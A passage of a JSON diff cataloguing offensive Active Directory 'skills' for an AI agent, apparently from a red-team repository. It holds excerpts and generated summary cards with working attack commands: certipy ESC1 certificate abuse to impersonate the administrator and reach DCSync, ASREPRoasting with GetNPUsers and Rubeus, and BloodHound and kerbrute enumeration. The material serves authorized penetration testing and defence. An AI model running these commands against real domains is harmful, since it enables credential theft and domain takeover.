+            "quote": "PHASES 1-2: host discovery + unauthenticated + authenticated enumeration"
+          },
+          {
+            "field": "does",
+            "quote": "kerbrute — user enumeration via Kerberos pre-auth (no account needed)"
+          },
+          {
+            "field": "does",
+            "quote": "bloodhound-python — AD graph data collection (requires valid creds)"
+          },
+          {
+            "field": "does",
+            "quote": "impacket-GetNPUsers — identify AS-REP roastable accounts"
+          },
+          {
+            "field": "does",
+            "quote": "Uses checkpoints (`.phase_X.done`) — re-run safely without repeating completed phases"
+          },
+          {
+            "field": "does",
+            "quote": "Emits a JSON summary via `---AD_SUMMARY_JSON---` markers for Claude to parse"
+          },
+          {
+            "field": "inputs",
+            "quote": "Accepts `<DC_IP> <DOMAIN> <OUT> [USERNAME] [PASSWORD_OR_HASH] [--phase=N]` as args"
+          },
+          {
+            "field": "inputs",
+            "quote": "If any of these are unknown, ask the user before proceeding."
+          },
+          {
+            "field": "outputs",
+            "quote": "Output: `$OUT/enum/nmap_dc.txt`, `$OUT/enum/live_hosts.txt`"
+          },
+          {
+            "field": "outputs",
+            "quote": "Output: `$OUT/bloodhound/*.zip` — import into BloodHound GUI for attack path analysis"
+          },
+          {
+            "field": "outputs",
+            "quote": "`impacket-GetNPUsers` — accounts with `UF_DONT_REQUIRE_PREAUTH` (AS-REP roastable) → `$OUT/hashes/asrep_hashes.txt`"
+          },
+          {
+            "field": "scenarios",
+            "quote": "Activate when the user wants to map an AD environment, enumerate users, groups, shares, trusts, SPNs, or BloodHound data before attacking."
+          },
+          {
+            "field": "prerequisites",
+            "quote": "Requires `USERNAME` + `PASSWORD` or `NTLM_HASH`."
+          },
+          {
+            "field": "prerequisites",
+            "quote": "**Connectivity first**: always verify `ping -c 1 $DC_IP` before running scripts"
+          },
+          {
+            "field": "limits",
+            "quote": "**Password spraying is NOT part of this skill** — that belongs in ad-exploitation"
+          },
+          {
+            "field": "limits",
+            "quote": "**Never install tools** without explicit permission"
+          }
+        ]
+      },
+      "input_format": "excerpt_only_v1"
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-vuln-assessment--performing-active-directory-vulnerability-assessment/SKILL.md",
+      "blob_sha": "2cf1fd66a8683ce1883085fa224b74364585b72a",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-vuln-assessment--performing-active-directory-vulnerability-assessment/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": null,
+      "model": null,
+      "status": "failed",
+      "last_error": "Skill card failed schema or evidence validation",
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "performing-active-directory-vulnerability-assessment",
+        "description": "Assess Active Directory security posture using PingCastle, BloodHound,"
+      },
+      "excerpt": "---\nname: performing-active-directory-vulnerability-assessment\ndescription: Assess Active Directory security posture using PingCastle, BloodHound,\n  and Purple Knight to identify misconfigurations, privilege escalation paths, and\n  attack vectors.\ndomain: cybersecurity\nsubdomain: vulnerability-management\ntags:\n- active-directory\n- pingcastle\n- bloodhound\n- purple-knight\n- ad-security\n- privilege-escalation\n- ldap\n- kerberos\nversion: '1.0'\nauthor: mahipal\nlicense: Apache-2.0\nd3fend_techniques:\n- Restore Object\n- Network Traffic Policy Mapping\n- Restore Configuration\n- Access Modeling\n- Operational Activity Mapping\nnist_csf:\n- ID.RA-01\n- ID.RA-02\n- ID.IM-02\n- ID.RA-06\nmitre_attack:\n- T1190\n- T1203\n- T1068\n- T1548\n- T1134\n---\n\n# Performing Active Directory Vulnerability Assessment\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n## Overview\n\nActive Directory (AD) is the primary identity and access management system in most enterprise environments, making it a critical attack target. This skill covers comprehensive AD security assessment using PingCastle for health checks, BloodHound for attack path analysis, and Purple Knight for security posture scoring. These tools identify misconfigurations, excessive privileges, Kerberos weaknesses, and lateral movement opportunities.\n\n\n## When to Use\n\n- When conducting security assessments that involve performing active directory vulnerability assessment\n- When following incident response procedures for related security events\n- When performing scheduled security testing or auditing activities\n- When validating security controls through hands-on testing\n\n## Prerequisites\n\n- Domain-joined workstation or domain admin access for scanning\n- PingCastle (https://github.com/netwrix/pingcastle)\n- BloodHound Community Edition with SharpHound collector\n- Purple Knight from Semperis (free community tool)\n- Python 3.9+ for analysis scripts\n- .NET Framework 4.7+ for PingCastle on Windows\n\n## Tool 1: PingCastle Health Check\n\n### Installation and Execution\n```powershell\n# Download PingCastle\nInvoke-WebRequest -Uri \"https://github.com/netwrix/pingcastle/releases/latest/download/PingCastle.zip\" `\n  -OutFile \"PingCastle.zip\"\nExpand-Archive PingCastle.zip -DestinationPath C:\\Tools\\PingCastle\n\n# Run health check against current domain\ncd C:\\Tools\\PingCastle\n.\\PingCastle.exe --healthcheck\n\n# Run health check against specific domain\n.\\PingCastle.exe --healthcheck --server dc01.corp.local --user CORP\\scanner_account --password P@ssw0rd\n\n# Run in scanner mode for multiple domains\n.\\PingCastle.exe --scanner --scannerlp\n\n# Generate consolidated report\n.\\PingCastle.exe --healthcheck --level Full\n```\n\n### PingCastle Scoring Categories\n\n| Category | Description | Risk Areas |\n|----------|------------|------------|\n| **Stale Objects** | Inactive accounts, old passwords, obsolete OS | Ghost accounts, expired credentials |\n| **Privileged Accounts** | Excessive admin rights, nested groups | Domain Admin sprawl, SID history |\n| **Trusts** | Forest and domain trust configurations | Transitive trust abuse, SID filtering |\n| **Anomalies** | Security setting deviations | GPO misconfigurations, schema issues |\n\n### Key PingCastle Checks\n```\n# Critical items to review in PingCastle report:\n- Accounts with \"Password Never Expires\" flag\n- Accounts with Kerberos pre-authentication disabled (AS-REP roastable)\n- Accounts with Kerberos delegation (unconstrained/constrained)\n- Domain Controllers running unsupported OS versions\n- AdminSDHolder permission modifications\n- Accounts in privileged groups (Domain Admins, Enterprise Admins, Schema Admins)\n- Trust relationships with SID filtering disabled\n- GPO vulnerabilities allowing privilege escalation\n```\n\n## Tool 2: BloodHound Attack Path Analysis\n\n### SharpHound Data Collection\n```powershell\n# Download SharpHound collector\n# https://github.com/SpecterOps/BloodHound/tree/main/packages/csharp/SharpHound\n\n# Run SharpHound collection (all methods)\n.\\SharpHound.exe --collectionmethods All --domain corp.local --zipfilename bloodhound_data.zip\n\n# Stealthy collection (minimal noise)\n.\\SharpHound.exe --collectionmethods Session,LoggedOn --domain corp.local --stealth\n\n# Collection with specific domain controller\n.\\SharpHound.exe --collectionmethods All --domain corp.local --domaincontroller dc01.corp.local\n\n# Run via PowerShell\nImport-Module .\\SharpHound.ps1\nInvoke-BloodHound -CollectionMethod All -Domain corp.local -OutputDirectory C:\\BH_Data\n```\n\n### BloodHound CE Setup\n```bash\n# Deploy BloodHound Community Edition with Docker\ncurl -L https://ghst.ly/getbhce -o docker-compose.yml\ndocker compose up -d\n\n# Access BloodHound CE at http://localhost:8080\n# Default credentials shown in docker compose logs\n\n# Upload SharpHound data through web UI or API\ncurl -X POST \"http://localhost:8080/api/v2/file-upload/start\" \\\n  -H \"Authorization: Bearer $BH_TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"fileName\": \"bloodhound_data.zip\"}'\n```\n\n### Critical BloodHound Queries\n```cypher\n# Find shortest path to Domain Admin\nMATCH p=shortestPath((u:User)-[*1..]->(g:Group {name:\"DOMAIN ADMINS@CORP.LOCAL\"}))\nWHERE u.name <> \"ADMINISTRATOR@CORP.LOCAL\"\nRETURN p\n\n# Find Kerberoastable accounts with admin privileges\nMATCH (u:User {hasspn:true})-[:MemberOf*1..]->(g:Group)\nWHERE g.name CONTAINS \"ADMIN\"\nRETURN u.name, u.serviceprincipalnames\n\n# Find computers where Domain Admins are logged in\nMATCH (c:Computer)-[:HasSession]->(u:User)-[:MemberOf*1..]->(g:Group {name:\"DOMAIN ADMINS@CORP.LOCAL\"})\nRETURN c.name, u.name\n\n# Find AS-REP roastable accounts\nMATCH (u:User {dontreqpreauth:true})\nRETURN u.name, u.description\n\n# Find unconstrained delegation hosts\nMATCH (c:Computer {unconstraineddelegation:true})\nWHERE NOT c.name CONTAINS \"DC\"\nRETURN c.name\n\n# Find GPO abuse paths\nMATCH p=(u:User)-[:GenericAll|GenericWrite|WriteOwner|WriteDacl]->(g:GPO)\nRETURN p\n```\n\n## Tool 3: Purple Knight Assessment\n\n```powershell\n# Download Purple Knight from https://www.purple-knight.com/\n# Run as domain admin or with appropriate read permissions\n\n.\\PurpleKnight.exe\n\n# Purple Knight checks 130+ security indicators across:\n# - Account Security (password policies, privileged accounts)\n# - AD Infrastructure (replication, DNS, LDAP signing)\n# - Group Policy (GPO permissions, security settings)\n# - Kerberos Security (delegation, encryption types, SPN)\n# - AD Delegation (AdminSDHolder, OU permissions)\n```\n\n### Purple Knight Score Categories\n| Score Range | Rating | Action Required |\n|------------|--------|----------------|\n| 90-100 | Excellent | Maintain current posture |\n| 75-89 | Good | Address high-risk findings |\n| 60-74 | Fair | Prioritize remediation plan |\n| 40-59 | Poor | Immediate remediation required |\n| 0-39 | Critical | Emergency response needed |\n\n## Common AD Vulnerabilities\n\n### 1. Kerberoasting Exposure\n```powershell\n# Find SPNs assigned to user accounts (Kerberoasting targets)\nGet-ADUser -Filter {ServicePrincipalName -ne \"$null\"} -Properties ServicePrincipalName |\n  Select-Object Name, ServicePrincipalName, PasswordLastSet, Enabled\n```\n\n### 2. AS-REP Roasting Exposure\n```powershell\n# Find accounts with pre-auth disabled\nGet-ADUser -Filter {DoesNotRequirePreAuth -eq $true} -Properties DoesNotRequirePreAuth |\n  Select-Object Name, DoesNotRequirePreAuth, Enabled\n```\n\n### 3. LLMNR/NBT-NS Poisoning Risk\n```powershell\n# Check if LLMNR is disabled via GPO\nGet-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\DNSClient\" -Name EnableMulticast -ErrorAction SilentlyContinue\n```\n\n### 4. Excessive Privileged Group Membership\n```powershell\n# Count members in critical groups\n$groups = @(\"Domain Admins\", \"Enterprise Admins\", \"Schema Admins\", \"Account Operators\", \"Backup Operators\")\nforeach ($group in $groups) {\n    $count = (Get-ADGroupMember -Identity $",
+      "card": null
+    },
+    {
+      "skill_path": "library/ad-attacks/adcs-abuse--offensive-adcs/SKILL.md",
+      "blob_sha": "129305d2e1c5ded583aa81294ef2a08506b0d1ab",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/adcs-abuse--offensive-adcs/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": "2026-12-10T16:55:23.319Z",
+      "model": "deepseek-flash",
+      "status": "ok",
+      "last_error": null,
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "offensive-adcs",
+        "description": "Active Directory Certificate Services abuse: Certipy enumeration, ESC1–ESC15 misconfigurations, enrollee-supplied SAN, ESC8 HTTP relay, UnPAC-the-Hash auth with PFX. Use when ADCS/PKI is deployed in the forest. Trigger: ADCS, Certipy, ESC1, ESC8, certificate template, Certified Pre-Owned."
+      },
+      "excerpt": "---\nname: offensive-adcs\ndescription: \"Active Directory Certificate Services abuse: Certipy enumeration, ESC1–ESC15 misconfigurations, enrollee-supplied SAN, ESC8 HTTP relay, UnPAC-the-Hash auth with PFX. Use when ADCS/PKI is deployed in the forest. Trigger: ADCS, Certipy, ESC1, ESC8, certificate template, Certified Pre-Owned.\"\n---\n\n# ADCS Abuse (ESC1–ESC15)\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\nMisconfigured templates and CA flags turn low priv into Domain Admin via certificates.\n\n## Quick Workflow\n\n1. `certipy find -vulnerable` (or Certify)\n2. Map ESC ID → exploit path\n3. Request cert / relay to enrollment\n4. `certipy auth -pfx` → TGT / NT hash\n5. DCSync or lateral with new principal\n\n---\n\n## Enum\n\n```bash\ncertipy find -u user@corp.local -p pass -dc-ip 10.0.0.1 -vulnerable -stdout\n```\n\n### Common ESC map\n\n| ID | Misconfig | Abuse |\n|----|-----------|-------|\n| ESC1 | Client Auth + ENROLLEE_SUPPLIES_SUBJECT | Cert with arbitrary UPN |\n| ESC2 | Any Purpose EKU | Flexible usage |\n| ESC3 | Enrollment Agent | On-behalf-of requests |\n| ESC4 | Weak template ACL | Rewrite → ESC1 |\n| ESC6 | EDITF_ATTRIBUTESUBJECTALTNAME2 | SAN on any template |\n| ESC7 | ManageCA | Approve pending |\n| ESC8 | HTTP enrollment + no EPA | NTLM relay → DC cert |\n| ESC9–10 | Weak cert mapping | UPN spoof mapping |\n| ESC11 | RPC enrollment relay | Relay without HTTP |\n| ESC13–15 | Policy / altSecID / EKUwu | Group/EKU tricks |\n\n```bash\ncertipy req -u user@corp.local -p pass -ca CORP-CA -template VulnTemplate   -upn administrator@corp.local\ncertipy auth -pfx administrator.pfx -dc-ip 10.0.0.1\n```\n\nESC8: combine with `offensive-ntlm-relay` + `offensive-ad-coercion`.\n\n---\n\n## Detection / Defender View\n\n- Audit template ACLs & CA flags; require EPA; disable HTTP enrollment if unused\n- Alert on unusual certificate requests for privileged UPNs\n\n---\n\n## Engagement Cheatsheet\n\n```text\n1) certipy find -vulnerable\n2) ESC1 req + auth  OR  ESC8 relay\n3) DCSync\n```\n\n## Key References\n\n- HackTricks: `windows-hardening/active-directory-methodology/`\n- Related: `offensive-active-directory` (index), sibling AD skills\n- SpecterOps Certified Pre-Owned; HT: `ad-certificates*`\n",
+      "card": {
+        "title_zh": "ADCS 证书服务滥用",
+        "purpose_zh": "针对已部署 ADCS/PKI 的 Active Directory 环境，枚举证书模板与 CA 配置中的 ESC1–ESC15 错误配置，并给出请求证书、中继注册、用 PFX 换取 TGT/NT 哈希的利用路径。",
+        "does": [
+          "用 certipy find -vulnerable 枚举存在漏洞的证书模板与 CA 标志",
+          "按 ESC1–ESC15 编号映射对应的错误配置与滥用方式",
+          "演示请求带任意 UPN 的证书并用 certipy auth 换取 TGT/NT 哈希",
+          "说明 ESC8 HTTP 注册中继需结合 NTLM 中继与 AD 强制认证技能",
+          "给出模板 ACL 与 CA 标志审计、启用 EPA 等防御检测要点"
+        ],
+        "inputs": [
+          "目标域账号与口令（如 user@corp.local）",
+          "域控 IP 地址",
+          "CA 名称与证书模板名称",
+          "目标特权 UPN（如 administrator@corp.local）"
+        ],
+        "outputs": [
+          "漏洞枚举结果（-vulnerable -stdout 输出）",
+          "申请到的证书文件（如 administrator.pfx）",
+          "由 PFX 认证得到的 TGT 或 NT 哈希"
+        ],
+        "scenarios": [
+          "对已部署 ADCS/PKI 的 AD 森林做授权渗透测试",
+          "排查证书模板与 CA 配置中的 ESC 类错误配置",
+          "验证 ESC8 HTTP 注册端点是否可被 NTLM 中继利用"
+        ],
+        "prerequisites": [
+          "目标森林中已部署 ADCS/PKI",
+          "具备可用的域账号凭据与域控 IP",
+          "环境中已安装 certipy（或 Certify）工具"
+        ],
+        "limits": [
+          "原文仅给出命令示例与 ESC 映射表，未说明具体版本兼容性或成功率",
+          "ESC8 需配合 NTLM 中继与 AD 强制认证技能使用",
+          "原文未说明授权范围、法律合规或回滚方式"
+        ],
+        "hosts": [
+          "未说明"
+        ],
+        "risk_flags": [
+          "shell",
+          "network"
+        ],
+        "tags": [
+          "安全",
+          "运维部署"
+        ],
+        "evidence": [
+          {
+            "field": "purpose_zh",
+            "quote": "Misconfigured templates and CA flags turn low priv into Domain Admin via certificates."
+          },
+          {
+            "field": "does",
+            "quote": "1. `certipy find -vulnerable` (or Certify)"
+          },
+          {
+            "field": "does",
+            "quote": "| ESC1 | Client Auth + ENROLLEE_SUPPLIES_SUBJECT | Cert with arbitrary UPN |"
+          },
+          {
+            "field": "does",
+            "quote": "certipy auth -pfx administrator.pfx -dc-ip 10.0.0.1"
+          },
+          {
+            "field": "does",
+            "quote": "ESC8: combine with `offensive-ntlm-relay` + `offensive-ad-coercion`."
+          },
+          {
+            "field": "does",
+            "quote": "- Audit template ACLs & CA flags; require EPA; disable HTTP enrollment if unused"
+          },
+          {
+            "field": "inputs",
+            "quote": "certipy find -u user@corp.local -p pass -dc-ip 10.0.0.1 -vulnerable -stdout"
+          },
+          {
+            "field": "inputs",
+            "quote": "certipy req -u user@corp.local -p pass -ca CORP-CA -template VulnTemplate   -upn administrator@corp.local"
+          },
+          {
+            "field": "outputs",
+            "quote": "4. `certipy auth -pfx` → TGT / NT hash"
+          },
+          {
+            "field": "scenarios",
+            "quote": "Use when ADCS/PKI is deployed in the forest."
+          },
+          {
+            "field": "prerequisites",
+            "quote": "Trigger: ADCS, Certipy, ESC1, ESC8, certificate template, Certified Pre-Owned."
+          },
+          {
+            "field": "limits",
+            "quote": "ESC8: combine with `offensive-ntlm-relay` + `offensive-ad-coercion`."
+          },
+          {
+            "field": "risk_flags",
+            "quote": "certipy find -u user@corp.local -p pass -dc-ip 10.0.0.1 -vulnerable -stdout"
+          }
+        ]
+      },
+      "input_format": "excerpt_only_v1"
+    },
+    {
+      "skill_path": "library/ad-attacks/asrep--ad-asreproasting/SKILL.md",
+      "blob_sha": "484f2d28a0d4097aad5c7ee519852b03904ba4a8",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/asrep--ad-asreproasting/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": null,
+      "model": null,
+      "status": "failed",
+      "last_error": "Skill card failed schema or evidence validation",
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "ad-asreproasting",
+        "description": "Active Directory ASREPRoasting workflow: discover accounts with Kerberos pre-authentication disabled, request AS-REP material safely, crack offline, validate impact, protect hash/plaintext artifacts, and report remediation. Triggers: ASREPRoast, AS-REP roast, ASREPRoasting, DONT_REQ_PREAUTH, preauth not required, GetNPUsers.py, Rubeus asreproast, hashcat 18200, Kerberos preauthentication, userAccountControl 4194304."
+      },
+      "excerpt": "---\nname: ad-asreproasting\ndescription: >\n  Active Directory ASREPRoasting workflow: discover accounts with Kerberos\n  pre-authentication disabled, request AS-REP material safely, crack offline,\n  validate impact, protect hash/plaintext artifacts, and report remediation.\n  Triggers: ASREPRoast, AS-REP roast, ASREPRoasting, DONT_REQ_PREAUTH,\n  preauth not required, GetNPUsers.py, Rubeus asreproast, hashcat 18200,\n  Kerberos preauthentication, userAccountControl 4194304.\nversion: 1.0.0\naction_class: active_attack\ngate_required: soft\nmaturity_level: practical_v1\nreview_status: peer_reviewed\n---\n# Active Directory ASREPRoasting\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n## Philosophy\nASREPRoasting is an **offline password audit for accounts that do not require Kerberos pre-authentication**. If `DONT_REQ_PREAUTH` is set, the KDC can return AS-REP data encrypted with key material derived from the user's password before the requester proves knowledge of that password. That material can then be cracked offline.\n\nOperator rules:\n1. **Scope first** — only test approved domains, DCs, OUs, accounts, and windows.\n2. **Enumerate before requesting** — find the misconfiguration with LDAP before producing KDC roast events.\n3. **Request once, crack offline** — do not turn ASREPRoasting into spraying or repeated online attempts.\n4. **Protect credentials** — AS-REP hashes and cracked plaintexts are sensitive material.\n5. **Validate minimally** — one benign auth check proves impact unless RoE authorizes more.\n\nThis skill assumes an authorized internal assessment. Pair with `ad-methodology-enum` for domain context and `ad-bloodhound-attack-paths` for privilege prioritization.\n\n---\n## Phase 0 — Scope, Inputs, and Workspace\nConfirm before touching LDAP or the KDC:\n- Domain(s), DCs, source host, test account, and time window are in scope.\n- The RoE separately authorizes enumeration, AS-REP requests, offline cracking, and credential validation.\n- No-password username testing is explicitly approved if you plan to use it.\n- Directory writes to set or clear `DONT_REQ_PREAUTH` are separately approved; they are not normal ASREPRoasting.\n- Storage, retention, redaction, and escalation rules for cracked credentials are known.\n\n```bash\nmkdir -p ad-asreproast/{ldap,users,hashes,cracked,evidence}\nchmod 700 ad-asreproast\nscript -q -a ad-asreproast/evidence/terminal.log\nexport DOMAIN='corp.example.local'\nexport REALM='CORP.EXAMPLE.LOCAL'\nexport DC_IP='10.0.0.10'\nexport DC_FQDN='dc01.corp.example.local'\nexport USER='analyst'\n```\n\nKerberos is time-sensitive:\n```bash\nsudo ntpdate \"$DC_FQDN\" || sudo chronyd -q \"server $DC_FQDN iburst\"\nkinit \"$USER@$REALM\"\nklist\n```\n\n---\n## Phase 1 — Know the Target Condition\n`DONT_REQ_PREAUTH` is a `userAccountControl` bit:\n\n| Item | Value | Meaning |\n|---|---:|---|\n| `DONT_REQ_PREAUTH` | `4194304` / `0x400000` | Kerberos pre-authentication is not required. |\n| LDAP bitwise OID | `1.2.840.113556.1.4.803` | Match accounts where a bit is set. |\n| Disabled bit | `2` / `0x2` | Exclude disabled accounts from normal impact counts. |\n| Hashcat mode | `18200` | Kerberos 5 AS-REP etype 23 (`$krb5asrep$23$...`). |\n\nEnabled-user LDAP filter:\n```text\n(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))\n```\n\nUsername enumeration by Kerberos errors (`PREAUTH_REQUIRED` vs `C_PRINCIPAL_UNKNOWN`) can reveal valid users, but it still generates KDC traffic for each candidate. Use only approved, throttled lists.\n\n---\n## Phase 2 — Enumerate Preauth-Not-Required Accounts\nGoal: build a target list and impact context before AS-REP collection.\n\n### Linux\n```bash\n# LDAP filter via ldapsearch; keep attributes focused.\nldapsearch -LLL -H \"ldap://$DC_FQDN\" -D \"$DOMAIN\\\\$USER\" -W \\\n  -b \"DC=corp,DC=example,DC=local\" \\\n  '(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))' \\\n  sAMAccountName userPrincipalName distinguishedName pwdLastSet memberOf adminCount userAccountControl \\\n  | tee ad-asreproast/ldap/preauth_not_required.ldif\n\n# bloodyAD equivalent.\nbloodyAD -u \"$USER\" -p '<PASS>' -d \"$DOMAIN\" --host \"$DC_IP\" get search \\\n  --filter '(&(userAccountControl:1.2.840.113556.1.4.803:=4194304)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))' \\\n  --attr sAMAccountName,userPrincipalName,pwdLastSet,memberOf,adminCount \\\n  | tee ad-asreproast/ldap/bloodyad_preauth.txt\n```\n\n### Windows\n```powershell\nNew-Item -ItemType Directory -Force .\\ad-asreproast\\ldap,.\\ad-asreproast\\hashes,.\\ad-asreproast\\evidence | Out-Null\n\nGet-ADUser -LDAPFilter '(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))' `\n  -Properties userPrincipalName,pwdLastSet,memberOf,adminCount,userAccountControl,Enabled |\n  Select SamAccountName,UserPrincipalName,Enabled,PwdLastSet,AdminCount,UserAccountControl,DistinguishedName |\n  Export-Csv .\\ad-asreproast\\ldap\\preauth_not_required.csv -NoTypeInformation\n\nGet-DomainUser -PreauthNotRequired -Properties samaccountname,userprincipalname,pwdlastset,memberof,admincount,useraccountcontrol |\n  Select samaccountname,userprincipalname,pwdlastset,admincount,useraccountcontrol,memberof |\n  Export-Csv .\\ad-asreproast\\ldap\\powerview_preauth.csv -NoTypeInformation\n```\n\nPrioritize enabled accounts with old `pwdLastSet`, human/service naming patterns, `adminCount=1`, privileged group membership, VPN/jump-box access, or BloodHound paths. De-prioritize disabled users, out-of-scope OUs, test accounts, and likely honey accounts.\n\n---\n## Phase 3 — Request AS-REP Hashes Surgically\nEvery successful roast request can log Event ID 4768 with pre-authentication type `0`. Request selected accounts unless broad collection is explicitly approved.\n\n### Linux — Impacket GetNPUsers\n```bash\n# Single known target — preferred.\nGetNPUsers.py \"$DOMAIN/\" -no-pass -usersfile <(printf '%s\\n' 'svc_legacy') \\\n  -dc-ip \"$DC_IP\" -format hashcat \\\n  -outputfile ad-asreproast/hashes/svc_legacy.asrep\n\n# Approved list; review target_sam.txt first, one sAMAccountName per line.\nGetNPUsers.py \"$DOMAIN/$USER:<PASS>\" -usersfile ad-asreproast/users/target_sam.txt \\\n  -dc-ip \"$DC_IP\" -format hashcat \\\n  -outputfile ad-asreproast/hashes/selected.asrep\n\n# Existing Kerberos ccache.\nGetNPUsers.py -k -no-pass \"$DOMAIN/\" -usersfile ad-asreproast/users/target_sam.txt \\\n  -dc-ip \"$DC_IP\" -format hashcat \\\n  -outputfile ad-asreproast/hashes/selected_kerb.asrep\n\n# Broad authenticated request only when RoE says yes.\nGetNPUsers.py \"$DOMAIN/$USER:<PASS>\" -request -dc-ip \"$DC_IP\" \\\n  -format hashcat -outputfile ad-asreproast/hashes/all_authorized.asrep\n```\n\nNo-password username testing is KDC probing plus roasting; use only approved, throttled lists (`GetNPUsers.py \"$DOMAIN/\" -no-pass -usersfile approved_usernames.txt ...`).\n\n### Windows — Rubeus / ASREPRoast.ps1\n```powershell\n.\\Rubeus.exe asreproast /user:svc_legacy /format:hashcat /nowrap /outfile:ad-asreproast\\hashes\\svc_legacy.asrep\n\n.\\Rubeus.exe asreproast /ldapfilter:'(&(userAccountControl:1.2.840.113556.1.4.803:=4194304)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))' /format:hashcat /nowrap /outfile:ad-asreproast\\hashes\\selected.asrep\n```\n\nOne valid `$krb5asrep$23$...` line per account is enough. Do not repeatedly roast the same account across tools unless you need cross-tool validation.\n\n---\n## Phase 4 — Hash Hygiene and Offline Cracking\nTreat hashes as credentials. Do not paste full hashes into chat, tickets, or screenshots.\n\n```bash\nchmod 600 ad-asreproast/hashes/* 2>/dev/null\ncat ad-asreproast/hashes/*.asrep 2>/dev/null \\\n  | grep '^\\$krb5asrep\\$23\\$' | sort -u \\\n  > ad-asreproast/hashes/asrep_",
+      "card": null
+    }
+  ]
+}
